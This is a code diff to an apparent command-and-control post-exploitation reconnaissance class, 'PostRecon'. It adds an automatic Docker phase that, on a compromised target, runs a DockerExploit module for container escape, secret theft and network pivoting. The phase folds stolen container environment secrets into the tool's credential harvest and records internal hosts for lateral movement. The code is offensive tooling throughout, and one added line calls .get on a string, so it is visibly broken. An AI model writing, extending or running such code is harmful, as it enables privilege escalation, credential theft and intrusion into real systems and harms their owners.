@@ -442,11 +442,12 @@ class PostRecon:
     # ═══════════════════════════════════════════════════════════
 
     async def full_recon(self) -> ReconReport:
-        """Run complete reconnaissance across all 6 phases.
+        """Run complete reconnaissance across all 7 phases.
 
         Returns a ReconReport with everything found on the target system.
         Typically takes 15-30 seconds depending on system size and
-        network speed.
+        network speed. If Docker is found, automatically runs Docker
+        exploitation for container escape, secret theft, and pivot.
         """
         start = time.time()
 
@@ -457,6 +458,34 @@ class PostRecon:
         await self.recon_credentials() # Phase 4: What secrets are here?
         await self.recon_services()    # Phase 5: What's running?
         await self.recon_files()       # Phase 6: What files matter?
+
+        # Phase 7: If Docker is running, exploit it
+        # Docker = instant root + access to all containers + internal networks
+        docker_running = any('docker' in str(s).lower() for s in self.report.running_services)
+        docker_socket = any('docker.sock' in str(f).get('path', '') for f in self.report.sensitive_files
+                            if isinstance(f, dict))
+        if docker_running or docker_socket:
+            try:
+                from c2.docker_exploit import DockerExploit
+                docker = DockerExploit(self.exec_fn, self.target)
+                docker_report = await docker.full_exploit()
+                # Merge Docker findings into main report
+                if docker_report.docker_available:
+                    self.report.docker_containers = docker_report.containers
+                    # Add Docker secrets to main credential harvest
+                    for secret in docker_report.secrets_found:
+                        self.report.tokens.append({
+                            'name': f'docker_{secret.get("container", "unk")}',
+                            'value': secret.get('env_var', '')[:50],
+                            'source': 'docker_container',
+                        })
+                    # Add Docker network hosts to internal hosts
+                    for container in docker_report.containers:
+                        ports = container.get('ports', '')
+                        if ports:
+                            self.report.internal_hosts.append(f'docker:{container["name"]}')
+            except Exception:
+                pass
 
         self.report.recon_duration = time.time() - start
         return self.report
